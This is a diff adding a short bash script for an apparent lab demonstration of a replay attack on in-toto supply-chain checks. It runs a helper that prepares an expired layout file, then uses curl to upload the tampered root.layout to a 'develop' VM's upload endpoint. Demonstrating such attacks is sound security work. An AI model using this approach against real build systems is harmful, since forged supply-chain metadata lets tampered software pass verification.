@@ -1,0 +1,20 @@
+#!/bin/bash
+# 実行権限：chmod +x attack_intoto_surreptitious_changes.sh
+set -e
+
+DEVELOP_LAYOUT=/home/vagrant/scudo/suppliers_repo/layout_file
+ATTACKER=/home/vagrant/scudo/attacker
+LAYOUT_KEY=/home/vagrant/scudo/in_toto/demo/owner_ecu01
+
+# develop VM で正規Layout fileの中身を確認
+echo ">>    developでLayout fileの内容を確認します。"
+read -p ">>    Enterキーを押すと次の処理に進みます。"
+
+# 有効期限切れLayout fileを作成
+echo ">>    過去の有効期限切れLayout fileを準備"    
+python3 ecu01/replay_layout.py
+
+# develop VMに有効期限切れroot.layoutを格納
+echo ">>    developに改ざんしたroot.layoutを格納"
+curl -F "file=@${ATTACKER}/ecu01/root.layout" \
+     -F "path=suppliers_repo/layout_file/"  http://develop:8000/upload
